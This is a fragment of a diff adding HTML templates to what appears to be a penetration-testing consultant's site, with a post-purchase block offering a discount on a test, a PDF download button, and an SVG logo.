+      <p data-offer>Sign up for a penetration test by <b data-until></b>, and the <span data-price></span> comes off its price. <a href="/request.html" target="_blank" rel="noopener">Ask about a test</a></p>
+      <p class="actions"><button class="btn btn-ink" type="button">Download the PDF</button></p>
+      <p class="buy-say" role="alert"></p>
+      <p class="small muted">Save the file now: this button is here until you close this tab. Lost it later? <a href="/contact.html" target="_blank" rel="noopener">Write to me</a> from the email address on the receipt, and I send it again.</p>
+    </div>
+  </template>
+  <!-- /part: buy -->
+  <!-- part: mark -->
+  <template data-window-mark><svg class="depth" viewBox="0 0 44 44" aria-hidden="true" focusable="false"><path class="floor" d="M22 27l15 5-15 5-15-5z"/><path class="way way-3" d="M13 19v13l6 1"/><path class="shop" d="M19 27h8v6h-8z"/><path class="floor" d="M22 16l16 5-16 5-16-5z"/><path class="way way-2" d="M30 10v11l-17-1"/><path class="floor" d="M22 4l18 6-18 6-18-6z"/><path class="way" d="M44 8l-14 2"/></svg></template>
+  <!-- /part: mark -->
+</body>
+</html>
